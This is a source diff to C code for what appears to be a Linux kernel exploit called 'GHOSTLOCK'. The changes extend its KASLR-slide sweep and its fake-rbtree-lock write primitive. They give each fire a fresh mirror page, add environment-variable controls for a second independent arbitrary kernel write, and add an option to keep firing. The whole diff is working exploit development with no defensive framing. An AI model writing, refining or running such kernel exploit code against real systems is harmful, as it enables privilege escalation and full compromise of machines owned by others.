@@ -76,6 +76,9 @@ static atomic_int slide_consume_last_sched_errno;
  * slot — the mirror-in-.bss geometry pins the true slide to
  * {guess-2MB, guess, guess+2MB}, so the fires sweep those three. */
 static atomic_int slide_fire_k;
+/* Fresh mirror page per fire: the walk leaves its rbtree in the fake
+ * lock, so reusing one page for a second fire walks garbage. */
+static atomic_int slide_fire_idx;
 /* while set, the stamp loop stops issuing setsockopt and spins in
  * userspace: the planted waiter fields are RESIDENT (the waiter thread
  * is parked in pause() whose frames stay above the region), so the
@@ -525,7 +528,8 @@ static void slide_stamp_build(int k) {
    * next sysctl read would call a data address as a function). */
   uint64_t leak_p = SLIDE_READ_PAIR_IMAGE + sweep;
   uint64_t bootid_data = SLIDE_RANDOM_BOOT_ID_DATA_IMAGE + sweep;
-  uint64_t mirror = SLIDE_MIRROR_LOCK_IMAGE + slide_slide;
+  uint64_t mirror = SLIDE_MIRROR_LOCK_IMAGE + slide_slide +
+                   0x1000ULL * (uint64_t)atomic_load(&slide_fire_idx);
   /* The fake lock page becomes a live rbtree during the walk (step [7]
    * enqueues the waiter into it). W2's *(P+8)=C and step [9]'s
    * wake_up_process(waiter->task) must therefore NOT alias that page:
@@ -643,6 +647,22 @@ static void slide_stamp_build(int k) {
     if (qe) {
       q[0] = (uint64_t)strtoull(qe, NULL, 16);
       q[3] = q[0];
+    }
+    if (atomic_load(&slide_fire_idx) == 1) {
+      /* second fire of a double: different P/C so the second write is
+       * observable independently of the first. */
+      const char *p2 = getenv("GHOSTLOCK_P2");
+      const char *c2 = getenv("GHOSTLOCK_C2");
+      if (p2) {
+        uint64_t v = (uint64_t)strtoull(p2, NULL, 16);
+        q[0] = v;
+        q[3] = v;
+      }
+      if (c2) {
+        uint64_t v = (uint64_t)strtoull(c2, NULL, 16);
+        q[2] = v;
+        q[5] = v;
+      }
     }
     const char *zb = getenv("GHOSTLOCK_ZBASE");
     if (zb) {
@@ -797,6 +817,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
       if (!atomic_load(&slide_consume_go)) {
         break;
       }
+      atomic_store(&slide_fire_idx, f);
       if (f > 0) {
         /* Release the freeze so the stamper re-plants the waiter fields,
          * then freeze again and fire. If the kernel cleared
@@ -928,7 +949,7 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
        * still points at the waiter, so any later walk reads these fields;
        * letting the loop re-stamp makes that walk read torn values (the
        * post-fire panics). The waiter thread spins in userspace instead. */
-      if (stext) {
+      if (stext && !getenv("GHOSTLOCK_KEEPGOING")) {
         break;
       }
       usleep(20000);
